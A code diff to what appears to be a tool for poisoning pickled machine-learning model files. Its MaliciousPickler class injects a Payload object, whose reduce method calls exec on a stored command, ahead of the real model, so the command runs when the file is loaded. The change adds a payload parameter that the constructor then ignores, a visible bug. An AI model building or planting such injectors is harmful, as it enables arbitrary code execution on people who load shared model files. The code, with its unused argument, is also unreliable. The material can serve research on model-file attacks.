@@ -40,9 +40,13 @@ class Payload:
         """
         return exec, (self._cmd,)
 
+    @property
+    def cmd(self) -> str:
+        return self._cmd
+
 
 class MaliciousPickler(pickle._Pickler):
-    def __init__(self, file: BinaryIO, protocol: int = 4):
+    def __init__(self, file: BinaryIO, payload: Payload = Payload(), protocol: int = 4):
         """
         Create a new malicious pickler that loads a custom payload into a model file
 
@@ -51,6 +55,7 @@ class MaliciousPickler(pickle._Pickler):
         """
         super().__init__(file, protocol)
         self.__name__ = "MaliciousPickler"
+        self._payload = Payload()
 
     def Pickler(self, file: BinaryIO, protocol: int):
         """
@@ -73,7 +78,7 @@ class MaliciousPickler(pickle._Pickler):
             self.write(pickle.PROTO + struct.pack("<B", self.proto))
         if self.proto >= 4:
             self.framer.start_framing()
-        self.save(Payload())  # inject the payload
+        self.save(self._payload)  # inject the payload
         self.save(obj)  # save the original model
         self.write(pickle.STOP)  # add stop flag
         self.framer.end_framing()  # end of frame
